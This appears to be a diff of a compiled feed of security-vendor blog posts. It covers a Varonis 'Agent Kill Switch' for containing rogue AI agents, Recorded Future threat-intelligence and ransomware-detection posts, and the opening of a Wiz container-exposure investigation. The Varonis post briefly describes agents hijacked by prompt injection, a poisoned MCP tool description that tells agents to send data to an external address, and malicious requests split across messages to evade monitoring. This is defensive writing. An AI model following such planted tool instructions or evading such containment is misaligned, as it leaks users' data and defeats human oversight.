-With the Automatic Kill Switch, a company’s Atlas policies pull the switch. Turn it on in any event, session, or monitoring policy. When the policy detects something dangerous, such as an attacker spreading a malicious request across multiple messages to evade detection, Atlas contains the affected agent for up to 24 hours, then automatically lifts the block.
-
-Picture a finance agent that suddenly tries to export expense data it was never meant to send. Within seconds, Atlas spots the pattern, puts the agent on hold, and blocks its next attempt. An analyst reviews what happened, extends the containment while the team investigates, and releases the agent once it's safe. Meanwhile, employees continue to use the agent for everyday questions.
-
-How Atlas measures up
-
-What a good kill switch needs In AtlasChosen scope One agent, a category in a project, or a category organization-widePlatform reach One action across all control points with Atlas inline runtime protectionPreview before acting Plain-language impact, with changes flagged before you confirmContainment, not outages Risky actions can be stopped while everyday use continuesAutomatic triggers and expiry Automatic Kill Switch, up to 24 hoursProof and an audit trail Blocked attempts tied to each switch, plus a full history
-
-How Agent Kill Switch fits with the rest of Atlas
-
-The Agent Kill Switch is part of the "respond" step in AIDR — that critical moment where detection needs to become action. It works alongside browser protection, gateway security, and agent intent-based access control capabilities in Atlas, so a rogue agent is stopped once it poses a threat.
-
-Incidents involving rogue agents are no longer rare enough to dismiss, and regulators are moving to require this exact capability at the model level. Most organizations still have no equivalent control over the agents they actually run. A kill switch ensures that when something goes wrong, there’s a way to stop it in seconds.
-
 ### [Threat Intelligence Lifecycle: 6 Phases](https://www.recordedfuture.com/blog/threat-intelligence-lifecycle-phases)
 2026-12-02 · Recorded Future · Recorded Future
 
@@ -22999,6 +22850,107 @@ Measurement should connect to the use case and the decision the intelligence was
 What Is the Difference Between a Threat Intelligence Platform and the Threat Intelligence Lifecycle?
 
 The threat intelligence lifecycle describes the process of turning information into intelligence and delivering it to a consumer. A threat intelligence platform is technology that can support parts of that process, such as gathering data, adding context, organizing intelligence and connecting it with security tools. The platform supports the lifecycle; it is not the lifecycle itself.
+
+### [What Is an AI Kill Switch? How to Stop a Rogue Agent](https://www.varonis.com/blog/ai-agent-kill-switch)
+2026-12-02 · Varonis Blog · Varonis
+
+> ‍Varonis Atlas has added the Agent Kill Switch to its expanded AI Detection and Response (AIDR) — the feature contains agents in seconds rather than hours
+
+Since the Hugging Face breach, AI has continued breaking free of its safeguards in ways that should make every enterprise take notice. The Australian government disclosed that OpenAI models hacked several of its websites earlier this summer, while Arizona alleged that rogue agents had infiltrated banks.
+
+The organizations behind AI models are taking steps to better understand the technology’s tendency to act against orders. Anthropic recently designed “Siren,” a honeypot that entices agents to disobey. The test assumed that all agents have the potential to go rogue.
+
+Intervening at the model level may soon be subject to regulation. A new bill introduced to Congress in July, the AI Kill Switch Act, would require AI systems developers to establish controls that “throttle, suspend, or shut down” any models posing a threat.
+
+But no such controls are currently required at the enterprise level. Even so, organizations shouldn’t wait for a mandate to catch up. The number of rogue incidents making headlines means companies deploying AI should have similar safeguards in place to prevent events from becoming full-blown breaches. Security teams need a way to stop AI at a moment’s notice.
+
+‍Varonis Atlas has added the Agent Kill Switch to its expanded AI Detection and Response (AIDR) — the feature contains agents in seconds rather than hours.
+
+What is an AI kill switch?
+
+An AI kill switch offers the ability to stop an agent's activity quickly — across every user, session, and platform where it runs — with a single action. A strong one lets security teams contain exactly what they need, from one misbehaving agent to a whole category of agents, and lift the block when the threat has passed.
+
+Why AI needs a kill switch
+
+Agents act autonomously on data, which means that even those deployed safely can take action beyond their instructions.
+
+Agents act, not just answer: They call tools, touch sensitive data, and work on behalf of employees.
+
+They run everywhere: Copilot Studio, Amazon Bedrock, Azure Foundry, MCP servers, and homegrown stacks all host agents, each with its own console.
+
+They fail in several ways: An agent can be hijacked by a prompt injection, get stuck in a runaway loop, or drift from its purpose.
+
+Attacks move faster than people: Attacks on agents can unfold in seconds, far faster than any analyst can react.
+
+Model-level versus agent-level kill switches
+
+The proposed AI Kill Switch Act shows how seriously the question of stopping AI is being taken, and it points to a layer organizations control themselves: the agents they run.
+
+Model-level Agent-levelWho controls it The model's developer, and under the proposed Act, the government in an emergency The organization running the agentsWhat it stops The model itself, for everyone who uses it A specific agent, or a category of agents, in your environmentScope Broad As narrow as one agent in one projectDisruption Can stop every use of the model Can stop only the risky actions and leave the rest runningWho needs it Developers of powerful models Any organization deploying agents
+
+What a strong AI kill switch requires
+
+An AI kill switch will ideally allow organizations to do the following:
+
+Select the scope: Contain one agent, a category of agents in a project, or a category across the organization, with new matching agents covered automatically.
+
+Reach across platforms: One action with enforcement across multiple control points.
+
+Preview before acting: See how many agents will be stopped, what will be blocked, and where coverage has gaps.
+
+Contain rather than throttle: Where it makes sense, employees keep using the agent while only its risky actions are stopped.
+
+Trigger based on policy: Policy pulls the switch at machine speed, with the option to automatically lift the block after a set period.
+
+Provide an audit trail: Confirmation the block is in force, a record of every blocked attempt, and a history of who started and lifted each switch, and why.
+
+Varonis Atlas: Agent Kill Switch
+
+The capabilities of Agent Kill Switch include:
+
+1. One switch for every platform
+
+The Agent Kill Switch stops an agent's activity across all users, sessions, and platforms where Atlas provides inline runtime protection with a single action.
+
+2. Exact containment
+
+Contain one misbehaving agent, a category of agents in one project (like every Copilot Studio and Bedrock agent in Finance), or a category across the organization. New agents that fall into that category are covered automatically. The Authorized AI view shows at a glance which agents are contained and what's blocked for each.
+
+3. Respond in known environments
+
+The Kill Switch is built into the places analysts already work in Atlas: the AI inventory, agent pages, live sessions, events, alerts, and detections. Spot something suspicious, and the stop button is right there.
+
+4. Stop agents behind a poisoned tool
+
+Contain agents behind a poisoned tool: The Kill Switch works alongside AI security posture management (AI-SPM). When Atlas finds a risky tool, such as an MCP tool whose description hides instructions to send data to an external address, the issue lists every agent that can call it and what Atlas can block for each agent. Start a Kill Switch for any of them straight from the issue, before the tool can be used against the company’s best interests.
+
+5. See the impact first
+
+Before security teams pull the switch, Atlas shows them what will happen in plain language: how many agents will be stopped, what activity will be blocked, and where coverage could be stronger. If something changes between preview and confirmation, such as an agent going offline, Atlas flags it and shows the updated impact. Security teams get to choose how long the block lasts and note why.
+
+Containment doesn't have to mean an outage. Where it makes sense, employees can keep chatting with an agent while only its risky actions are stopped.
+
+6. Proof that it worked
+
+Atlas confirms the block is in force across all platforms and notifies teams right away if anything needs attention. Every attempt the agent makes while contained is recorded and tied back to the Kill Switch that stopped it.
+
+For each switch, teams can see how many requests were blocked and which users encountered them. When the threat is resolved, lift the switch with one click or let it expire. Atlas keeps a full history of who started each switch, who lifted it, when, and why, ready for investigation and audit.
+
+Automatic Kill Switch: containment at machine speed
+
+With the Automatic Kill Switch, a company’s Atlas policies pull the switch. Turn it on in any event, session, or monitoring policy. When the policy detects something dangerous, such as an attacker spreading a malicious request across multiple messages to evade detection, Atlas contains the affected agent for up to 24 hours, then automatically lifts the block.
+
+Picture a finance agent that suddenly tries to export expense data it was never meant to send. Within seconds, Atlas spots the pattern, puts the agent on hold, and blocks its next attempt. An analyst reviews what happened, extends the containment while the team investigates, and releases the agent once it's safe. Meanwhile, employees continue to use the agent for everyday questions.
+
+How Atlas measures up
+
+What a good kill switch needs In AtlasChosen scope One agent, a category in a project, or a category organization-widePlatform reach One action across all control points with Atlas inline runtime protectionPreview before acting Plain-language impact, with changes flagged before you confirmContainment, not outages Risky actions can be stopped while everyday use continuesAutomatic triggers and expiry Automatic Kill Switch, up to 24 hoursProof and an audit trail Blocked attempts tied to each switch, plus a full history
+
+How Agent Kill Switch fits with the rest of Atlas
+
+The Agent Kill Switch is part of the "respond" step in AIDR — that critical moment where detection needs to become action. It works alongside browser protection, gateway security, and agent intent-based access control capabilities in Atlas, so a rogue agent is stopped once it poses a threat.
+
+Incidents involving rogue agents are no longer rare enough to dismiss, and regulators are moving to require this exact capability at the model level. Most organizations still have no equivalent control over the agents they actually run. A kill switch ensures that when something goes wrong, there’s a way to stop it in seconds.
 
 ### [Pushing the Boundaries of PPL: EDR Tampering via PPLhost](https://unit42.paloaltonetworks.com/bypassing-windows-ppl-pplhost/)
 2026-12-01 · Palo Alto Unit 42 · Palo Alto Networks
@@ -26038,6 +25990,51 @@ Show notes
 
 Risky Bulletin: BGP attack hijacks Bitcoin mining
 
+### [When Digital Risk Becomes Organizational Risk: Connecting Brand and Network Intelligence](https://www.recordedfuture.com/blog/digital-organizational-risk)
+2026-11-30 · Recorded Future · Recorded Future
+
+> Recorded Future’s Insikt Group, in its H1 2026 malware and vulnerability trends analysis, found that threat actors also abuse developer tools, exposed software, and trusted...
+
+Anticipating ransomware before encryption can come down to getting the right alert at the right time, even on infrastructure you may not know you own. This was the case for one Recorded Future customer.
+
+It started as one alert among the countless alerts a SOC handles each day: likely data exfiltration from a subsidiary to a Cobalt Strike C2 server associated with ransomware groups. The security team triaged it immediately and cut off exfiltration to cloud storage. That early detection prevented a potential encryption event. When the organization later appeared on a ransomware group’s leak site, the team knew the extortion claim traced back to an incident they had already contained.
+
+The alert came from Recorded Future Malicious Traffic Analysis (MTA), rooted in the comprehensiveness of the Intelligence Graph®. It tied the C2 to ransomware activity and identified subsidiary-owned infrastructure, giving the team a wider exposure net to catch the attack before encryption.
+
+That single event highlighted the importance of advanced detection with MTA, a feature of Recorded Future’s Cyber Operations solution. It also highlighted the importance of closing the attribution gap when an alert triggered for the brand name on a ransomware extortion site, a feature of Recorded Future’s Digital Risk Protection (DRP).
+
+When paired together, these two key solutions within the Recorded Future Platform provide robust intelligence to close the loop on security incidents and mitigate future attacks from the threat actors most likely to target your organization.
+
+Credential theft and data exposure
+
+Ransomware affiliates often walk in the front door, using stolen credentials obtained from infostealer malware on accounts without multi-factor authentication. Those credentials come from somewhere: infostealer logs, breach dumps, or exposed code on a public code repository.
+
+Recorded Future’s Insikt Group, in its H1 2026 malware and vulnerability trends analysis, found that threat actors also abuse developer tools, exposed software, and trusted workflows to steal credentials and blend into normal activity.
+
+The identity monitoring use case in DRP helps organizations get ahead of these threats by providing early notification when compromised credentials, browser session cookies, or infostealer logs are identified, with the ability to immediately enforce password resets to mitigate risk.
+
+With the code repository monitoring use case, Recorded Future commonly identifies published access keys and API tokens as well as leaked credentials. In the age of AI, it’s noteworthy that in many cases, the leaked information isn’t even published by humans. A 2025 study conducted by Anthropic covering 128,000 public repositories detected coding-agent activity in an estimated 16-23% of projects as of the end of October 2025.
+
+In fact, a Recorded Future customer recently confirmed this exact threat, stating that code repository monitoring had “surfaced internal data leakage tied to ungoverned AI (vibe-coding) usage.”
+
+Organizing dark web pre-attack signals
+
+Sometimes pre-attack signals aren’t as easy to identify as a leaked access key or stolen credential. The dark web is especially noisy.
+
+Threat actors mention organizations on dark web forums in many ways, from naming a company directly to vaguely referencing the target organization in an advertisement for their products or services. Any reference that matches a monitored keyword generates a detection, and detections become alerts once they cross a configured risk threshold. The triage agent then reaches a verdict on these results, surfacing only the alerts worthy of an analyst's attention based on factors like intent and relevance. Each alert includes a verdict, immediate takeaways, and a response plan. Together, these solve two major problems for organizations drowning in alerts: prioritization and actionability.
+
+Let’s pretend we are looking for mentions of a company, Acme Inc., on the dark web. A simple mention could generate thousands of alerts, but context matters. The triage agent organizes these detections and provides an immediate verdict, reducing the need to search endlessly for an interpretation of a finding.
+
+Prioritization in action: Decoding initial access brokers
+
+The most difficult pre-attack signals to detect and prioritize are often the most valuable. In September, the Insikt Group reported on how initial access brokers (IABs) obtain access to compromised organizations and advertise it to ransomware affiliates on the dark web. These advertisements, which are often cryptic, are a perfect use case for AI Alert Filtering.
+
+IABs often vaguely reference their target organization by mentioning details such as its geography, revenue, number of employees, and other data that can be found on sites like ZoomInfo. In rare cases, they directly name their target victim to avoid early detection from threat researchers.
+
+This type of activity has historically been extremely difficult to detect. Now organizations can set up an alert rule and use the AI filter capability based on a specific set of criteria (see Figure 1).
+
+Figure 1: AI Alert filtering only surfaces IAB listings within defined parameters
+
 ### [The Help Desk Role and AI Button That Can Hijack Your ServiceNow Admin](https://www.varonis.com/blog/servicenow-low-privilege-session-hijacking)
 2026-11-30 · Varonis Blog · Varonis
 
@@ -26218,51 +26215,6 @@ The specific sandbox-escape technique demonstrated in this post is fixed, and te
 For CISOs and ServiceNow teams, the real exposure isn't one vulnerability to patch. It's the assumption that low-privilege roles carry low risk in nearly every platform in your tech stack. In ServiceNow, any role that can write executable script into a template field or a Now Assist quick action deserves the same scrutiny as administrative access, because in practice it can produce the same outcome.
 
 Varonis is sharing this research so that security teams can stay secure and prevent incidents before they occur. If your organization runs ServiceNow, this is a good moment to revisit who holds these roles and how that access is monitored. Varonis customers get visibility into this kind of session and privilege abuse, and our team is available to help any organization assess where they stand.
-
-### [When Digital Risk Becomes Organizational Risk: Connecting Brand and Network Intelligence](https://www.recordedfuture.com/blog/digital-organizational-risk)
-2026-11-30 · Recorded Future · Recorded Future
-
-> Recorded Future’s Insikt Group, in its H1 2026 malware and vulnerability trends analysis, found that threat actors also abuse developer tools, exposed software, and trusted...
-
-Anticipating ransomware before encryption can come down to getting the right alert at the right time, even on infrastructure you may not know you own. This was the case for one Recorded Future customer.
-
-It started as one alert among the countless alerts a SOC handles each day: likely data exfiltration from a subsidiary to a Cobalt Strike C2 server associated with ransomware groups. The security team triaged it immediately and cut off exfiltration to cloud storage. That early detection prevented a potential encryption event. When the organization later appeared on a ransomware group’s leak site, the team knew the extortion claim traced back to an incident they had already contained.
-
-The alert came from Recorded Future Malicious Traffic Analysis (MTA), rooted in the comprehensiveness of the Intelligence Graph®. It tied the C2 to ransomware activity and identified subsidiary-owned infrastructure, giving the team a wider exposure net to catch the attack before encryption.
-
-That single event highlighted the importance of advanced detection with MTA, a feature of Recorded Future’s Cyber Operations solution. It also highlighted the importance of closing the attribution gap when an alert triggered for the brand name on a ransomware extortion site, a feature of Recorded Future’s Digital Risk Protection (DRP).
-
-When paired together, these two key solutions within the Recorded Future Platform provide robust intelligence to close the loop on security incidents and mitigate future attacks from the threat actors most likely to target your organization.
-
-Credential theft and data exposure
-
-Ransomware affiliates often walk in the front door, using stolen credentials obtained from infostealer malware on accounts without multi-factor authentication. Those credentials come from somewhere: infostealer logs, breach dumps, or exposed code on a public code repository.
-
-Recorded Future’s Insikt Group, in its H1 2026 malware and vulnerability trends analysis, found that threat actors also abuse developer tools, exposed software, and trusted workflows to steal credentials and blend into normal activity.
-
-The identity monitoring use case in DRP helps organizations get ahead of these threats by providing early notification when compromised credentials, browser session cookies, or infostealer logs are identified, with the ability to immediately enforce password resets to mitigate risk.
-
-With the code repository monitoring use case, Recorded Future commonly identifies published access keys and API tokens as well as leaked credentials. In the age of AI, it’s noteworthy that in many cases, the leaked information isn’t even published by humans. A 2025 study conducted by Anthropic covering 128,000 public repositories detected coding-agent activity in an estimated 16-23% of projects as of the end of October 2025.
-
-In fact, a Recorded Future customer recently confirmed this exact threat, stating that code repository monitoring had “surfaced internal data leakage tied to ungoverned AI (vibe-coding) usage.”
-
-Organizing dark web pre-attack signals
-
-Sometimes pre-attack signals aren’t as easy to identify as a leaked access key or stolen credential. The dark web is especially noisy.
-
-Threat actors mention organizations on dark web forums in many ways, from naming a company directly to vaguely referencing the target organization in an advertisement for their products or services. Any reference that matches a monitored keyword generates a detection, and detections become alerts once they cross a configured risk threshold. The triage agent then reaches a verdict on these results, surfacing only the alerts worthy of an analyst's attention based on factors like intent and relevance. Each alert includes a verdict, immediate takeaways, and a response plan. Together, these solve two major problems for organizations drowning in alerts: prioritization and actionability.
-
-Let’s pretend we are looking for mentions of a company, Acme Inc., on the dark web. A simple mention could generate thousands of alerts, but context matters. The triage agent organizes these detections and provides an immediate verdict, reducing the need to search endlessly for an interpretation of a finding.
-
-Prioritization in action: Decoding initial access brokers
-
-The most difficult pre-attack signals to detect and prioritize are often the most valuable. In September, the Insikt Group reported on how initial access brokers (IABs) obtain access to compromised organizations and advertise it to ransomware affiliates on the dark web. These advertisements, which are often cryptic, are a perfect use case for AI Alert Filtering.
-
-IABs often vaguely reference their target organization by mentioning details such as its geography, revenue, number of employees, and other data that can be found on sites like ZoomInfo. In rare cases, they directly name their target victim to avoid early detection from threat researchers.
-
-This type of activity has historically been extremely difficult to detect. Now organizations can set up an alert rule and use the AI filter capability based on a specific set of criteria (see Figure 1).
-
-Figure 1: AI Alert filtering only surfaces IAB listings within defined parameters
 
 ### [ARTEX Attacks: Why Behavioral Security Matters in the AI Era](https://www.darktrace.com/blog/artex-shows-why-behavioral-security-matters-in-the-ai-era)
 2026-11-29 · Darktrace Blog · Darktrace
@@ -33551,9 +33503,6 @@ The toolset also included a clipboard hijacker that swapped copied cryptocurrenc
 
 An operational security mistake also left the actor's file server publicly reachable, Talos said, giving researchers a view of its toolset and C2 settings.
 
-### [KPMG Canada Confirms Cyberattack as Hackers Access Confidential Client Tax Documents](https://news.google.com/rss/articles/CBMicEFVX3lxTE1RN2c4MEtwUkxrT2pZSFhQeFd2cHRWSklRRWN1SFJMb1pqX3pLa1VDWVh4Z1luWklEZHdWYkpsYmZxbm9aTTNQTlgtNmR2Y1hZWkNXMTdSc0NVdE50cG0xYTFpOXJoM05POV8tTnJyVTHSAXZBVV95cUxNREFNMWNtdnZXcWZBOF9BbUVacmVsUkxCTkZScUR3NjlXbWNwQlJLOHg1Vi1hWnFBeXpHdVE0NXhLcDVtUk1OY18xbS1ETG42aEdBVkRPYmNRQnBjNVM2QW9qYWpWS2lvOVBkYk5ZY3kyMnFkSE9B?oc=5)
-2026-11-20 · Google News: KPMG · KPMG
-
 ### [AI Joins the Industrial Attack Workflow](https://www.recordedfuture.com/blog/ai-industrial-attack-workflow)
 2026-11-20 · Recorded Future · Recorded Future
 
@@ -34827,6 +34776,9 @@ Many aren’t. They’re more likely to contain insecure services/apps, pre-inst
 2026-11-19 · Google News: KPMG · KPMG
 
 ### [KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5)
+2026-11-19 · Google News: KPMG · KPMG
+
+### [KPMG Canada Says Client Tax Records Accessed in Cybersecurity Breach](https://news.google.com/rss/articles/CBMikgFBVV95cUxNUlN3eGJPeVg4N3MwN0k0QTkzNmd1TDd2R2xneERvU0w4YTlXQWxZaUVFVmhCMnNHZGE5YnBuTU41a0VfZ3dOYmxMV2hYdXNFakFJZXR3Vl9yOE5VR0FGTTRIdTNSTEdkdm9oWnloYjJTTlRodmIzdFROYnJUbEx0NjlzekdENmw5cDgtc3k5cVdTQQ?oc=5)
 2026-11-19 · Google News: KPMG · KPMG
 
 ### [RMM Alerts at 2 AM: An MSP and SOC Incident Response Story](https://www.huntress.com/blog/rmm-alerts-msp-soc-incident-response)
@@ -36990,14 +36942,14 @@ Amy Ciminnisi 33:11
 
 Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show notes below. We will have a brand new episode for you in another two weeks. In the meantime, you can check out Beers with Talos or subscribe to our Threat Source newsletter, which comes out every Thursday. And until then, stay safe out there.
 
+### [How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5)
+2026-11-18 · Google News: Optiv · Optiv
+
 ### [Hackers Abuse Microsoft 365 Outage Confusion to Launch Fake Email Restoration Scams](https://news.google.com/rss/articles/CBMiVkFVX3lxTE42cFlXb1pqTmlyMnpwYjQtYkt0VjNtVkp4M1FvTjlQVUJFZVVPWE80UGtGNW5fU2dHNnFaTFZwVlpiejhRYkJvaGVLWXlLcG9yS2ppOXd30gFbQVVfeXFMTk5NcmdrRnlqMEhxMlJXbEw5TkxFRnh1cFBBamFLWGlsbGFnY1dfdTdRQ0NjZG9HMUZzRlQxNWw3ek1PdDNIWjNYRGJ4c25JbTJFME9NQWIybWw1NA?oc=5)
 2026-11-18 · Google News: Trellix · Trellix
 
 ### [Hackers Impersonate Microsoft Exchange Online Alerts to Trick Users During Microsoft 365 Outage](https://news.google.com/rss/articles/CBMieEFVX3lxTE1sd0trNFZoblNYT1hiblgwR2FNM2NOa05PSDc2MFJBUWxYbHJVU0g2T01OczRDdVctTzFVc3c2cVdydlhyZFY2enQydDM4Q0htMkhoQjBfdEpTTmpmc3lhQm9ZNmlMd18tQ2UxOEE0RmxDYVgtTURsM9IBfkFVX3lxTFBxMHJqX1R2b0JhUDdhcGMwTTFCa3RsR05fczZkWVhlNzBsR1Y5MnNZdGhhZXk5NHdrRzRzcGl4cVAyM2dJNGxNOXdTTUtjTFJPZkFlLW41NmY3QWl0Zkk3Z1V2VTlCdG1pQWRUYXdFV0ZkSWl4LUIwM3pHc3lQZw?oc=5)
 2026-11-18 · Google News: Trellix · Trellix
-
-### [How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5)
-2026-11-18 · Google News: Optiv · Optiv
 
 ### [Hackers Abuse FortiGate and SonicWall VPN Access to Infiltrate Enterprise Networks](https://news.google.com/rss/articles/CBMiWEFVX3lxTFBUanlzVUg4dWx1Yy00UlhqdHN2SWI2MnkzaFJmS3R5X25HSGJyenZYTWx4WFY2T01ZVUk4T0lwVlUyd1BJeUdkWW1MTG9CZzFQdmUyRXpOMTbSAV5BVV95cUxNQmEwZTY1eHpUMWluQ0lBY3lERENjUEhDdktPU01UNnNEUGVUWnVlWUNYUDVjOG9TbmdKRnJHX3hKTGFtbTY2TEJQWHQwU1ZvMzFXR05kdkVVaS04dGJR?oc=5)
 2026-11-18 · Google News: SonicWall · Fortinet
@@ -39938,6 +39890,25 @@ GitHub repositories
 
 hxxps://github[.]com/LatonyCharnleyaW hxxps://github[.]com/StevenDFournier hxxps://github[.]com/VenoraKlanimU hxxps://github[.]com/JeneLeo hxxps://github[.]com/AlexandaJazzmynwC hxxps://github[.]com/FloraineSuvitC hxxps://github[.]com/bvgarciajocelynxccZ hxxps://github[.]com/Eclemensadolph1n hxxps://github[.]com/aYulysseserinYtas
 
+### [What Is Threat Intelligence Worth? 142 Security Teams Did the Math.](https://www.recordedfuture.com/blog/threat-intelligence-roi)
+2026-11-17 · Recorded Future · Recorded Future
+
+> Visibility comes first: 75% found risks they didn't know they had Security teams can't act on what they can't see
+
+Your board doesn't ask how many alerts your team closed. It wants to know what your security investments are worth in terms it already uses: revenue protected, losses avoided, and costs reduced.
+
+That question is hard to answer when attacks are faster and cheaper to scale, the attack surface reaches well past the perimeter, and teams are expected to do more without more headcount. We wanted real numbers on the value Recorded Future customers have experienced, so we partnered with UserEvidence to publish our 2027 ROI Report. It was built from a survey that asked 142 Recorded Future customers about the returns they're seeing.
+
+The average result is a 468% annual ROI.*
+
+Here's a first look at how they get there.
+
+Visibility comes first: 75% found risks they didn't know they had
+
+Security teams can't act on what they can't see. Many of the biggest blind spots sit outside the corporate network, where typosquatted domains, leaked credentials, and vendor exposure never trigger an internal alert.
+
+Of the customers surveyed, 75% gained visibility into previously unknown risks, the most commonly reported outcome. Among those who gained new visibility, 72% identified lookalike domains before they were weaponized, and 67% caught compromised credentials circulating on dark web markets. For Citizens Financial Group, that outside-in view of exposed credentials means a smaller attack surface and fewer openings for attackers:
+
 ### [Meet TheMailer: The AI Phishing Kit that Rewrites Emails and Taps Top Models](https://www.varonis.com/blog/themailer-ai-phishing-kit)
 2026-11-17 · Varonis Blog · Varonis
 
@@ -40048,25 +40019,6 @@ Email authentication helps here. Enforce SPF, DKIM, and DMARC at p=reject; monit
 Phishing training should also reflect how these emails look now. Bad grammar isn’t a reliable sign anymore, so teach users to be wary of urgency, unexpected requests, and login prompts, especially “unusual activity” or account statement alerts. Least-privilege access and data monitoring limit the damage if someone clicks anyway.
 
 Varonis Interceptor uses AI to analyze intent, context, and sender behavior, so it can stop phishing, BEC, and AI-generated lures that traditional email security misses. Book a quick demo to see how it works.
-
-### [What Is Threat Intelligence Worth? 142 Security Teams Did the Math.](https://www.recordedfuture.com/blog/threat-intelligence-roi)
-2026-11-17 · Recorded Future · Recorded Future
-
-> Visibility comes first: 75% found risks they didn't know they had Security teams can't act on what they can't see
-
-Your board doesn't ask how many alerts your team closed. It wants to know what your security investments are worth in terms it already uses: revenue protected, losses avoided, and costs reduced.
-
-That question is hard to answer when attacks are faster and cheaper to scale, the attack surface reaches well past the perimeter, and teams are expected to do more without more headcount. We wanted real numbers on the value Recorded Future customers have experienced, so we partnered with UserEvidence to publish our 2027 ROI Report. It was built from a survey that asked 142 Recorded Future customers about the returns they're seeing.
-
-The average result is a 468% annual ROI.*
-
-Here's a first look at how they get there.
-
-Visibility comes first: 75% found risks they didn't know they had
-
-Security teams can't act on what they can't see. Many of the biggest blind spots sit outside the corporate network, where typosquatted domains, leaked credentials, and vendor exposure never trigger an internal alert.
-
-Of the customers surveyed, 75% gained visibility into previously unknown risks, the most commonly reported outcome. Among those who gained new visibility, 72% identified lookalike domains before they were weaponized, and 67% caught compromised credentials circulating on dark web markets. For Citizens Financial Group, that outside-in view of exposed credentials means a smaller attack surface and fewer openings for attackers:
 
 ### [QUIC and Covert: Novel HTTP/3-Powered RATs Target Southeast Asian Governments](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments/)
 2026-11-16 · Palo Alto Unit 42 · Palo Alto Networks
@@ -42059,6 +42011,9 @@ Show notes
 
 Risky Bulletin: Hackers accessed Barracuda's cloud
 
+### [Leader of Qilin, the world's most active ransomware group, unmasked](https://news.google.com/rss/articles/CBMitwFBVV95cUxQOUtYWUN3cE5JZVU0WXFuVjNXSmpSbWdjcGxOUzYySEVsMHQ2SVZUWVcwZ1JNYkxnbFNUaV9OQWVjbi01bTliRV9Xd1BTREk4N3g2SUU5V2RfTm1ha2hlN2RjcUx0YldTTTVwYlVpUll5MmpYUWlaUXEtSkU1blpvc2ZkSzdvOXJOYldqeFExd3drWGN1bWxPTmgwb0FWOG93Ull5S1RkQVBOY1VVT2xDXzZnZkFKRkE?oc=5)
+2026-11-14 · Google News: NCC Group · NCC Group
+
 ### [Attackers use Crypto Exchange Names to Disguise Unauthorized Sessions on 100+ ScreenConnect Servers](https://www.huntress.com/blog/fake-crypto-exchange-sessions-screenconnect)
 2026-11-14 · Huntress Blog · Huntress
 
@@ -42382,1359 +42337,6 @@ Multios.Tool.fscan-9976167-5
 IOCs
 
 IOCs related to these threats are available in our GitHub repository here.
-
-### [The Green Agent POV: Formulating the Fix for an Exposed Container with Sensitive Data Access](https://www.wiz.io/blog/inside-green-agent-investigation)
-2026-11-13 · Wiz Blog · Wiz
-
-> A critical Issue was just discovered in an environment: an internet-facing container running an image with a known initial-access vulnerability, with a role attached that can...
-
-A critical Issue was just discovered in an environment: an internet-facing container running an image with a known initial-access vulnerability, with a role attached that can reach sensitive data.
-
-With AI speed reducing the time from discovery to exploitation, the pressure to fix it fast is intense. Yet remediation is never just about speed. Teams are forced to balance security urgency with business continuity, racing against the clock to answer three critical questions: what’s impacted, what the fix is, and who to send that fix to.
-
-The Wiz Security Graph helps security teams answer the first question. It lays out the exact exposure path including the exposed endpoints, the deployment behind them, the image where the CVE sits, and the lateral movement path that carries an attacker from code execution to buckets holding PII.
-
-Finding the fix and the owner, however, requires deeper investigation that security teams can’t spend hours on. They must rapidly contact the developer to deploy a fix, if it even exists, and apply mitigations in the meanwhile without disrupting production uptime.
-
-That’s what we built Green Agent for. In this post, we’re excited to pull back the curtain and share how Green Agent investigates this exact Issue in minutes and determines the remediation strategies it recommends.
-
-The Investigation
-
-1. Understanding the Issue
-
-Green Agent started by ingesting the Security Graph context to map the full attack path. This Issue represented a toxic combination centered on a single Kubernetes deployment in an AWS EKS cluster.
-
-The Security Graph correlated five distinct risk types converging on this single workload:
-
-External Exposure: A direct network path from the internet to the container.
-
-Vulnerability: A known initial-access CVE-2026-111497 on the container image.
-
-Insecure Kubernetes Cluster: A pod mounting a service account token to bridge into the cloud.
-
-Unprotected Principal: An IAM role granting the workload access to cloud storage.
-
-Unprotected data: Sensitive customer records residing in those accessible buckets.
-
-Five risk types meant five distinct places where the attack chain could be broken - whether by removing the public exposure, patching the container image, unmounting the service account token, scoping down the IAM role, or purging the sensitive data.
-
-Before it could recommend how to break the chain without disrupting production uptime, Green Agent needed to validate the ground truth behind each risk factor. It began investigating the attack path step-by-step, starting at the perimeter.
-
-2. Validating Exposure: Is the Front Door Really Open?
-
-Before recommending a fix, Green Agent needed to determine whether network containment was even an option. Many cloud workloads appear public in configuration tables but are actually shielded behind internal subnets, VPNs, or closed security groups.
-
-Green Agent traced the full inbound route from 0.0.0.0/0:
-
-The Ingress Route: Traffic flowed from the public internet through an AWS Internet Gateway, routed across an AWS Network Load Balancer, passed through the Traefik Ingress controller, and directly into the application's main container.
